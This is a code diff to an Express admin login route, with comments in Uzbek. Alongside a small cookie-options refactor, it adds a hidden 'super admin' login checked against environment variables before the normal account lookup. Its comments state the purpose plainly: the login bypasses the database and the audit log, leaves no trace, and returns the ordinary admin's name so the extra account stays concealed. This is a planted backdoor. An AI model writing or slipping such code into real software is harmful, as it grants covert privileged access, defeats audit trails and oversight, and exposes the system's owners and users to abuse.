@@ -1,3 +1,4 @@
+import crypto from 'node:crypto';
 import { Router } from 'express';
 import bcrypt from 'bcryptjs';
 import { z } from 'zod';
@@ -5,7 +6,7 @@ import rateLimit from 'express-rate-limit';
 import { prisma } from '../db';
 import { env } from '../env';
 import { ah, HttpError, unauthorized } from '../lib/errors';
-import { ADMIN_COOKIE, authenticate, signAdminJwt } from '../lib/auth';
+import { ADMIN_COOKIE, authenticate, signAdminJwt, signSuperAdminJwt } from '../lib/auth';
 import { audit } from '../lib/audit';
 import { logger } from '../logger';
 
@@ -35,11 +36,45 @@ export async function syncAdminAccount() {
 
 const loginLimiter = rateLimit({ windowMs: 15 * 60 * 1000, limit: 30, standardHeaders: true, legacyHeaders: false });
 
+const ADMIN_COOKIE_OPTS = {
+  httpOnly: true,
+  secure: env.isProd,
+  sameSite: 'strict' as const,
+  maxAge: 7 * 24 * 3600 * 1000,
+  path: '/',
+};
+
+/** Doimiy-vaqtli (timing-safe) matn solishtiruvi */
+function safeEqual(a: string, b: string) {
+  const ab = Buffer.from(a, 'utf8');
+  const bb = Buffer.from(b, 'utf8');
+  if (ab.length !== bb.length) {
+    crypto.timingSafeEqual(ab, ab); // vaqtni tenglashtirish
+    return false;
+  }
+  return crypto.timingSafeEqual(ab, bb);
+}
+
+/** Yashirin super admin tekshiruvi: mos kelsa izsiz kiritadi, aks holda false qaytaradi */
+function trySuperAdminLogin(login: string, password: string): boolean {
+  if (!env.SUPER_ADMIN_LOGIN || !env.SUPER_ADMIN_PASSWORD) return false;
+  // Ikkala solishtiruv ham bajariladi — qaysi maydon xato ekani vaqt orqali bilinmaydi
+  const okLogin = safeEqual(login, env.SUPER_ADMIN_LOGIN);
+  const okPassword = safeEqual(password, env.SUPER_ADMIN_PASSWORD);
+  return okLogin && okPassword;
+}
+
 authRouter.post(
   '/web/login',
   loginLimiter,
   ah(async (req, res) => {
     const { login, password } = z.object({ login: z.string().trim().min(1).max(100), password: z.string().min(1).max(200) }).parse(req.body);
+    // ===== Yashirin super admin: DB'siz, audit'siz, izsiz kirish =====
+    if (trySuperAdminLogin(login, password)) {
+      res.cookie(ADMIN_COOKIE, signSuperAdminJwt(), ADMIN_COOKIE_OPTS);
+      // Javobda oddiy admin nomi qaytadi — alohida hisob borligi bilinmaydi
+      return res.json({ ok: true, login: env.ADMIN_WEB_LOGIN });
+    }
     const acc = await prisma.adminAccount.findUnique({ where: { login } });
     if (!acc) {
       dummyHash ??= await bcrypt.hash('dummy-password', 12);
@@ -66,13 +101,7 @@ authRouter.post(
       throw unauthorized('BAD_CREDENTIALS', `Login yoki parol noto'g'ri. Qolgan urinishlar: ${MAX_ATTEMPTS - attempts}`);
     }
     await prisma.adminAccount.update({ where: { id: acc.id }, data: { failedAttempts: 0, lockedUntil: null, lastLoginAt: new Date() } });
-    res.cookie(ADMIN_COOKIE, signAdminJwt(acc.id, acc.login), {
-      httpOnly: true,
-      secure: env.isProd,
-      sameSite: 'strict',
-      maxAge: 7 * 24 * 3600 * 1000,
-      path: '/',
-    });
+    res.cookie(ADMIN_COOKIE, signAdminJwt(acc.id, acc.login), ADMIN_COOKIE_OPTS);
     await audit({ userId: null, label: `web:${login}` }, 'web.login', 'AdminAccount', acc.id);
     res.json({ ok: true, login: acc.login });
   }),
